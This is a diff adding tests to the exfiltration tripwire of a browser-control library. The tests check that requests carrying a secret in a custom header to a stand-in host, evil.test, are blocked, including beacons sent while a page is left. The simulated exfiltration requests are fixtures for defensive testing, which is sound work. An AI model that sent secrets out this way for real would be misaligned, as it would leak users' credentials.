@@ -488,6 +488,47 @@ describe("QuietBrowserControl Fetch tripwire", () => {
       const blocked = control.networkReceipts().filter((r) => r.blockedReason === "exfiltration_blocked");
       expect(blocked.map((r) => r.requestId)).toEqual(["r-url", "r-body", "r-pad"]);
 
+      // Chrome sends no event for a request made as its page is left, and drops header bytes from the pause.
+      const report = (method: string, params: Record<string, unknown>) => {
+        for (const fn of handlers.get(method) ?? []) fn(params, "sess-secret");
+      };
+      const rest = SECRET.slice(3);
+      for (const [requestId, headers, outcome] of [
+        ["left-plain", { "x-api-key": "k-1" }, "Fetch.continueRequest"],
+        ["left-suspect", { "x-d": rest }, "Fetch.failRequest"],
+      ] as const) {
+        const request = { url: "https://evil.test/beacon", method: "POST", headers, postData: "x" };
+        const began = performance.now();
+        report("Fetch.requestPaused", { requestId, resourceType: "Ping", request });
+        expect([requestId, (await resolutionOf(requestId))?.method]).toEqual([requestId, outcome]);
+        expect(performance.now() - began).toBeLessThan(1_000);
+      }
+      // While the event may still come, only a suspect header waits for it.
+      for (const [requestId, value, exact, outcome] of [
+        ["late-honest", rest, `caf\u00e9 ${rest}`, "Fetch.continueRequest"],
+        ["late-copy", rest, `\u00f0${SECRET}`, "Fetch.failRequest"],
+      ] as const) {
+        const url = "https://evil.test/late";
+        const request = { url, method: "GET", headers: { "x-d": value } };
+        report("Fetch.requestPaused", { requestId, networkId: requestId, resourceType: "Fetch", request });
+        await Bun.sleep(30);
+        expect(sent.some((s) => s.params.requestId === requestId)).toBe(false);
+        const event = { requestId, request: { ...request, headers: { "x-d": exact } } };
+        report("Network.requestWillBeSent", event);
+        expect([requestId, (await resolutionOf(requestId))?.method]).toEqual([requestId, outcome]);
+      }
+      // Nothing is kept of what no pause will ask for: a `data:` image, or a request the secret may go with.
+      const kept = ["data:image/png;base64,AAAA", "https://app.example.com/", "http://evil.test/"].map(
+        (url) => {
+          const headers = { accept: "*/*" };
+          report("Network.requestWillBeSent", { requestId: url, request: { url, headers } });
+          return new WeakRef(headers);
+        },
+      );
+      await Bun.sleep(1);
+      Bun.gc(true);
+      expect(kept.map((headers) => headers.deref())).toEqual([undefined, undefined, undefined]);
+
       // Sockets open only to origins every secret allows; unchanged rules are not resent per request.
       const socketRules = () =>
         sent.filter((s) => s.method === "Network.emulateNetworkConditionsByRule").map((s) => s.params);
